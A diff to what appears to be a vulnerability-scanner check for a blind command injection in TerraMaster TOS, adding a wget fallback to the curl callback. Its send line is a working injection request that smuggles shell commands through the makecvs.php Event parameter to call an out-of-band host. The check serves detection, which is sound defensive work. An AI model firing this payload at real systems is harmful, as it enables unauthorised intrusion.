@@ -24,7 +24,8 @@
 #      read-back returned.
 #   2. Blind fallback, OOB callback (QoD 97, only when OOB is configured and
 #      step 1 did not fire). Same injection point, the command is
-#      `curl -s -o /dev/null http://<oob>/<a>$()<b>` where <a><b> = oob_token;
+#      `curl -s -o /dev/null <url> || wget -q -O /dev/null <url>` (wget only
+#      runs if curl is missing/fails), <url> = http://<oob>/<a>$()<b>, where <a><b> = oob_token;
 #      the token is split by an empty $() so only a real shell rebuilds the
 #      callback path. Output goes to /dev/null, nothing is stored.
 #
@@ -155,7 +156,7 @@ steps:
     port: "{{port}}"
     timeout_secs: 10
     condition: "oob_enabled"
-    send: "GET /include/makecvs.php?Event=http%7Ccurl%20-s%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%7C%7C HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    send: "GET /include/makecvs.php?Event=http%7Ccurl%20-s%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%7C%7Cwget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%7C%7C HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
     store_as: oob_req
 
   - id: wait-callback
@@ -167,5 +168,5 @@ steps:
       finding:
         confidence_delta: 0.67
         qod: 97
-        evidence: "TerraMaster TOS blind command injection confirmed via /include/makecvs.php Event parameter: a shell collapsed the $()-split OOB token and the injected curl fetched the per-run OOB URL (HTTP callback received)"
+        evidence: "TerraMaster TOS blind command injection confirmed via /include/makecvs.php Event parameter: a shell collapsed the $()-split OOB token and the injected curl/wget fetched the per-run OOB URL (HTTP callback received)"
       stop: true
